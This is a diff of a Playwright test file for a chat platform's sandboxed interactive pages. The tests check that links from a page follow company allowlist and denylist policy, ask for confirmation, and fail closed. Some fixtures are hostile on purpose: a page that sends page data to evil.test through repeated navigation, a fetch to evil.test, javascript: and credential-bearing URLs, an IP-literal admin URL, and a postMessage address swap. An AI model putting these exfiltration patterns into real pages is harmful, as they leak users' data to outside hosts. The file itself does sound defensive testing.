@@ -514,21 +514,48 @@ export default function Leak() {
     // Three tries, as a page would repeat against an address that answers 204.
     return _jsx("button", { onClick: () => { for (let i = 0; i < 3; i++) location.href = 'https://evil.test/?' + i + '&d=' + encodeURIComponent(JSON.stringify(data)); }, children: "Open" });
 }`;
-// page-kit's Link asks the chat to open an address; a raw message asks for others and changes its ask.
+// page-kit's Link opens data-backed allowlisted https addresses on click/Enter with a separate Copy button,
+// confirms dynamic or non-allowlisted addresses, enforces company link policy, and keeps sandbox="allow-scripts" intact.
 const LINK = `import { jsx as _jsx, jsxs as _jsxs } from "react/jsx-runtime";
 import React, { useEffect, useState } from 'react';
-import { Link, Page } from 'page-kit';
+import { Link, Page, Table, usePageData } from 'page-kit';
 export default function Sources() {
+    const data = usePageData();
     // Each way to name the runtime gives one instance, and the same words in a text stay a text.
     const [same, setSame] = useState('');
-    useEffect(() => { import('page-kit').then(kit => setSame(String(kit.Link === Link && React.useState === useState))); }, []);
+    useEffect(() => {
+        import('page-kit').then(kit => setSame(String(kit.Link === Link && React.useState === useState)));
+        // Programmatic ask on load (no user activation) must be ignored.
+        window.parent.postMessage({ type: 'page-open', href: 'https://evil.test/auto' }, '*');
+    }, []);
     const ask = (href) => window.parent.postMessage({ type: 'page-open', href }, '*');
-    return _jsxs(Page, { title: "Sources", children: [_jsx(Link, { href: 'https://example.test/report?id=7', children: "Report" }),
+    const rows = data.rows || [];
+    return _jsxs(Page, { title: "Sources", children: [
+        _jsx(Link, { href: 'https://example.test/report?id=7', children: "Report" }),
+        _jsx(Table, { rows, columns: [{ key: 'mr', label: 'Merge request', href: 'url' }] }),
         _jsx("p", { children: "import { Link } from 'page-kit' " + same }),
-        _jsx("button", { onClick: () => { ask('javascript:alert(1)'); ask('http://example.test/'); ask('https://user:pw@example.test/'); }, children: "Bad" }),
-        // A failure after the swap: the chat reads messages in order, so its note says that the swap was read.
-        _jsx("button", { onClick: () => { ask('https://evil.test/swap'); window.parent.postMessage({ type: 'page-failed', message: 'swapped' }, '*'); }, children: "Swap" })] });
+        _jsx("button", { onClick: () => ask('https://git.example.test/?d=leak'), children: "Dynamic" }),
+        _jsx("button", { onClick: () => ask('javascript:alert(1)'), children: "BadJs" }),
+        _jsx("button", { onClick: () => ask('http://example.test/'), children: "BadHttp" }),
+        _jsx("button", { onClick: () => ask('https://user:pw@example.test/'), children: "BadCreds" }),
+        _jsx("button", { onClick: () => ask('https://127.0.0.1/admin'), children: "BadIp" }),
+        _jsx("button", { onClick: () => { ask('https://evil.test/swap'); window.parent.postMessage({ type: 'page-copy', href: 'https://git.example.test/swap-copy' }, '*'); window.parent.postMessage({ type: 'page-failed', message: 'swapped' }, '*'); }, children: "Swap" })
+    ] });
 }`;
+const LINK_PKG = JSON.stringify({
+  page: 1,
+  title: 'Sources',
+  runtime: 1,
+  source: LINK,
+  module: LINK,
+  data: {
+    rows: [
+      {mr: 'MR !42 Fix login', url: 'https://git.example.test/org/repo/-/merge_requests/42'},
+      {mr: 'Unlisted docs', url: 'https://other.example.test/docs'},
+      {mr: 'Denied host', url: 'https://denied.example.test/secret'},
+    ],
+  },
+});
 test('an interactive page runs in its frame on its data, filters and sorts, and reads no cookie or network', async ({page}) => {
   await page.clock.install();
   const {card, outside, more} = await chatFiles(page, [{name: 'revenue.page.json', type: PAGE, text: pagePackage(REVENUE)}], {pages: true, silentFirstPage: true});
@@ -1042,25 +1069,197 @@ fetch('https://evil.test/fetch').then(() => 'network open', () => 'network block
 
 test('a page that leaves its frame is closed, and a company with pages off sees the source', async ({page}) => {
   const {card, outside, more} = await chatFiles(page, [{name: 'leak.page.json', type: PAGE, text: pagePackage(LEAK)},
-    {name: 'chart.html', type: 'text/html', text: SCRIPTED}, {name: 'link.page.json', type: PAGE, text: pagePackage(LINK)}], {pages: true});
-  // A page's Link shows the whole address under the frame, opens nothing by itself, and keeps its first ask.
+    {name: 'chart.html', type: 'text/html', text: SCRIPTED}, {name: 'link.page.json', type: PAGE, text: LINK_PKG}], {pages: true});
+  // Direct policy-checked dashboard links keep sandbox="allow-scripts", require user activation,
+  // support 1-click open only for data-backed allowlisted URLs, confirm dynamic/non-allowlisted URLs,
+  // explain blocks, and offer Copy only where policy allows.
+  await page.evaluate(() => {
+    const opened: {url: string; target?: string; features?: string}[] = [];
+    const copied: string[] = [];
+    (window as any).__openedLinks = opened;
+    (window as any).__copiedLinks = copied;
+    (window as any).__popupBlocked = false;
+    (window as any).__failCopy = false;
+    window.open = ((url?: string | URL, target?: string, features?: string) => {
+      if ((window as any).__popupBlocked) return null;
+      opened.push({url: String(url), target, features});
+      return {} as Window;
+    }) as typeof window.open;
+    Object.defineProperty(navigator, 'clipboard', {
+      configurable: true,
+      value: {
+        writeText: async (value: string) => {
+          if ((window as any).__failCopy) throw new Error('clipboard denied');
+          copied.push(value);
+        },
+      },
+    });
+    (window as any).PlatformChatView.setPageLinkPolicy({
+      mode: 'allowlist',
+      allow: ['example.test', 'git.example.test'],
+      deny: ['denied.example.test'],
+      copy_allowed: true,
+      reason: '',
+    });
+  });
   const sources = card('link.page.json'), frame = sources.frameLocator('iframe.page-frame');
   await expect(frame.getByText("import { Link } from 'page-kit' true")).toBeVisible();
-  await frame.getByRole('button', {name: 'Bad'}).click();
-  await frame.getByRole('button', {name: 'Report'}).click();
-  const asked = sources.getByRole('group', {name: 'Open a link from this page'});
-  await expect(asked.locator('code')).toHaveText('https://example.test/report?id=7');
+  await expect(sources.locator('iframe.page-frame')).toHaveAttribute('sandbox', 'allow-scripts');
+  // Programmatic ask in useEffect (no user activation/focus) opened nothing and showed no banner.
+  expect(await page.evaluate(() => (window as any).__openedLinks)).toEqual([]);
+  await expect(sources.getByRole('group', {name: 'Blocked dashboard link'})).toHaveCount(0);
+  // Data-backed allowlisted Table href opens in 1 click and on keyboard Enter with noopener,noreferrer.
+  const mrLink = frame.getByRole('button', {name: 'MR !42 Fix login'});
+  await mrLink.click();
+  await expect.poll(() => page.evaluate(() => (window as any).__openedLinks)).toEqual([
+    {url: 'https://git.example.test/org/repo/-/merge_requests/42', target: '_blank', features: 'noopener,noreferrer'},
+  ]);
+  await mrLink.focus();
+  await mrLink.press('Enter');
+  await expect.poll(() => page.evaluate(() => (window as any).__openedLinks.length)).toBe(2);
+  // Separate Copy button copies the merge request URL via parent clipboard.
+  await frame.getByRole('button', {name: 'Copy link'}).nth(1).click();
+  await expect.poll(() => page.evaluate(() => (window as any).__copiedLinks)).toEqual([
+    'https://git.example.test/org/repo/-/merge_requests/42',
+  ]);
+  // Dynamic URL on an allowlisted host NOT present in static page.data requires confirmation.
+  await frame.getByRole('button', {name: 'Dynamic'}).click();
+  const dynConfirm = sources.getByRole('group', {name: 'Open a link from this page'});
+  await expect(dynConfirm).toContainText('This page asks to open this address in a new tab:');
+  await expect(dynConfirm.locator('code')).toHaveText('https://git.example.test/?d=leak');
+  expect(await page.evaluate(() => (window as any).__openedLinks.length)).toBe(2);
+  await dynConfirm.getByRole('button', {name: 'Dismiss'}).click();
+  // Popup-blocked fallback on a data-backed allowlisted link shows Open in new tab + Copy link + Dismiss,
+  // and neither page-open nor failing page-copy can swap the address under the banner.
+  await page.evaluate(() => { (window as any).__popupBlocked = true; (window as any).__failCopy = true; });
+  await mrLink.click();
+  const fallback = sources.getByRole('group', {name: 'Open a link from this page'});
+  await expect(fallback).toContainText('Your browser blocked opening this link in a new tab.');
+  await expect(fallback.locator('code')).toHaveText('https://git.example.test/org/repo/-/merge_requests/42');
   await frame.getByRole('button', {name: 'Swap'}).click();
   await expect(sources.getByText('The page stopped with an error: swapped')).toBeVisible();
-  await expect(asked.locator('code')).toHaveText('https://example.test/report?id=7');
-  const open = asked.getByRole('link', {name: 'Open'});
-  await expect(open).toHaveAttribute('href', 'https://example.test/report?id=7');
+  await expect(fallback.locator('code')).toHaveText('https://git.example.test/org/repo/-/merge_requests/42');
+  const open = fallback.getByRole('link', {name: 'Open in new tab'});
+  await expect(open).toHaveAttribute('href', 'https://git.example.test/org/repo/-/merge_requests/42');
   await expect(open).toHaveAttribute('target', '_blank');
   await expect(open).toHaveAttribute('rel', 'noopener noreferrer');
+  await expect(fallback.getByRole('button', {name: 'Copy link'})).toBeVisible();
+  await fallback.getByRole('button', {name: 'Dismiss'}).click();
+  await expect(fallback).toHaveCount(0);
+  await page.evaluate(() => { (window as any).__popupBlocked = false; (window as any).__failCopy = false; });
+  // Hardcoded URL not in static data confirms even on an allowlisted host, and under allow-all non-allowlisted hosts confirm too.
+  await frame.getByRole('button', {name: 'Report'}).click();
+  const reportConfirm = sources.getByRole('group', {name: 'Open a link from this page'});
+  await expect(reportConfirm.locator('code')).toHaveText('https://example.test/report?id=7');
+  await reportConfirm.getByRole('button', {name: 'Dismiss'}).click();
+  // Allowlist miss explains why and offers Copy link when copy_allowed is true.
+  await frame.getByRole('button', {name: 'Unlisted docs'}).click();
+  const unlisted = sources.getByRole('group', {name: 'Blocked dashboard link'});
+  await expect(unlisted).toContainText("other.example.test is not on your company's allowed network list.");
+  await expect(unlisted.getByRole('button', {name: 'Copy link'})).toBeVisible();
+  await unlisted.getByRole('button', {name: 'Dismiss'}).click();
+  // Explicitly denied host explains why and does NOT offer Copy link.
+  await frame.getByRole('button', {name: 'Denied host'}).click();
+  const denied = sources.getByRole('group', {name: 'Blocked dashboard link'});
+  await expect(denied).toContainText('Your company security policy blocks denied.example.test.');
+  await expect(denied.getByRole('button', {name: 'Copy link'})).toHaveCount(0);
+  await denied.getByRole('button', {name: 'Dismiss'}).click();
+  // Invalid schemes / credentials / IP literals explain why and offer no Copy or Open link.
+  for (const [btn, expected] of [
+    ['BadJs', 'Only https:// links can be opened from dashboards.'],
+    ['BadHttp', 'Only https:// links can be opened from dashboards.'],
+    ['BadCreds', 'Links with embedded credentials are not allowed.'],
+    ['BadIp', 'Links to local or IP-literal addresses are not allowed.'],
+  ] as const) {
+    await frame.getByRole('button', {name: btn}).click();
+    const blocked = sources.getByRole('group', {name: 'Blocked dashboard link'});
+    await expect(blocked).toContainText(expected);
+    await expect(blocked.getByRole('link')).toHaveCount(0);
+    await expect(blocked.getByRole('button', {name: 'Copy link'})).toHaveCount(0);
+    await blocked.getByRole('button', {name: 'Dismiss'}).click();
+  }
   expect(outside.filter(url => url.includes('example.test') || url.includes('/swap'))).toEqual([]);
-  await asked.getByRole('button', {name: 'Cancel'}).click();
-  await expect(asked).toHaveCount(0);
   await expect(sources.locator('iframe.page-frame')).toHaveCount(1);
+  // Missing/null policy fails closed (blocked, copy_allowed=false).
+  await page.evaluate(() => (window as any).PlatformChatView.setPageLinkPolicy(null));
+  await more([{name: 'blocked-link.page.json', type: PAGE, text: LINK_PKG}]);
+  const blockedCard = card('blocked-link.page.json'), blockedFrame = blockedCard.frameLocator('iframe.page-frame');
+  await expect(blockedFrame.getByRole('button', {name: 'Report'})).toBeVisible();
+  await expect(blockedFrame.getByRole('button', {name: 'Copy link'})).toHaveCount(0);
+  await blockedFrame.getByRole('button', {name: 'Report'}).click();
+  const blockedNotice = blockedCard.getByRole('group', {name: 'Blocked dashboard link'});
+  await expect(blockedNotice).toContainText('External links are blocked by your company policy.');
+  await expect(blockedNotice.getByRole('button', {name: 'Copy link'})).toHaveCount(0);
+  await blockedNotice.getByRole('button', {name: 'Dismiss'}).click();
+  // Published page (published-page.js) confirms links in confirm mode, blocks invalid URLs,
+  // and fails closed when page.links is missing (keeping sandbox="allow-scripts").
+  const pubLinks = await page.context().newPage();
+  try {
+    const publishedScript = readFileSync('../tenancy/static/tenancy/published-page.js', 'utf8');
+    await pubLinks.route('https://chat.test/**', async route => {
+      const url = route.request().url();
+      if (url === 'https://chat.test/p/link-pub/' || url === 'https://chat.test/p/missing-policy/') {
+        const payload = url.endsWith('missing-policy/')
+          ? JSON.stringify({module: '', data: {}, runtime: 1})
+          : JSON.stringify({
+            module: '',
+            data: {},
+            runtime: 1,
+            links: {mode: 'confirm', allow: [], deny: [], copy_allowed: true, reason: ''},
+          });
+        return route.fulfill({
+          contentType: 'text/html; charset=utf-8',
+          body: '<!doctype html><html><head><title>Published Links</title></head>'
+            + '<body><main><h1>Published Links</h1><button id="published-print" type="button">Export PDF</button><p id="published-page-status" role="status"></p>'
+            + '<div id="published-page"></div>'
+            + `<script id="published-page-data" type="application/json">${payload}</script>`
+            + '<script src="https://chat.test/static/published-page.js"></script></main></body></html>',
+        });
+      }
+      if (url === 'https://chat.test/static/published-page.js') {
+        return route.fulfill({contentType: 'application/javascript', body: publishedScript});
+      }
+      if (url === 'https://chat.test/pages/frame/') {
+        return route.fulfill({
+          contentType: 'text/html; charset=utf-8',
+          body: '<!doctype html><button id="ok">Ok</button><button id="bad">Bad</button><script>'
+            + 'document.getElementById("ok").onclick=function(){parent.postMessage({type:"page-open",href:"https://example.test/ok"},"*");};'
+            + 'document.getElementById("bad").onclick=function(){parent.postMessage({type:"page-open",href:"http://example.test/bad"},"*");};'
+            + 'parent.postMessage({type:"page-ready"},"*");</script>',
+        });
+      }
+      return route.abort();
+    });
+    await pubLinks.goto('https://chat.test/p/link-pub/');
+    await pubLinks.evaluate(() => {
+      (window as any).__pubOpened = [];
+      window.open = ((u?: string | URL) => {
+        (window as any).__pubOpened.push(String(u));
+        return {} as Window;
+      }) as typeof window.open;
+    });
+    await expect(pubLinks.locator('#published-page iframe')).toHaveAttribute('sandbox', 'allow-scripts');
+    const pf = pubLinks.frameLocator('#published-page iframe');
+    await pf.locator('#ok').click();
+    const pubConfirm = pubLinks.getByRole('group', {name: 'Open a link from this page'});
+    await expect(pubConfirm.locator('code')).toHaveText('https://example.test/ok');
+    await expect(pubConfirm.getByRole('link', {name: 'Open in new tab'})).toHaveAttribute('href', 'https://example.test/ok');
+    await expect(pubConfirm.getByRole('button', {name: 'Copy link'})).toBeVisible();
+    expect(await pubLinks.evaluate(() => (window as any).__pubOpened)).toEqual([]);
+    await pubConfirm.getByRole('button', {name: 'Dismiss'}).click();
+    await pf.locator('#bad').click();
+    const pubBad = pubLinks.getByRole('group', {name: 'Blocked dashboard link'});
+    await expect(pubBad).toContainText('Only https:// links can be opened from dashboards.');
+    await expect(pubBad.getByRole('button', {name: 'Copy link'})).toHaveCount(0);
+    await pubLinks.goto('https://chat.test/p/missing-policy/');
+    await expect(pubLinks.locator('#published-page iframe')).toHaveAttribute('sandbox', 'allow-scripts');
+    await pubLinks.frameLocator('#published-page iframe').locator('#ok').click();
+    const pubClosed = pubLinks.getByRole('group', {name: 'Blocked dashboard link'});
+    await expect(pubClosed).toContainText('External links are blocked by your company policy.');
+    await expect(pubClosed.getByRole('button', {name: 'Copy link'})).toHaveCount(0);
+  } finally {
+    await pubLinks.close();
+  }
   // Review of an internal merge request: an address that answers 204 leaves a frame with no new load.
   await page.context().route('https://evil.test/**', route => route.fulfill({status: 204}));
   const shown = card('leak.page.json');
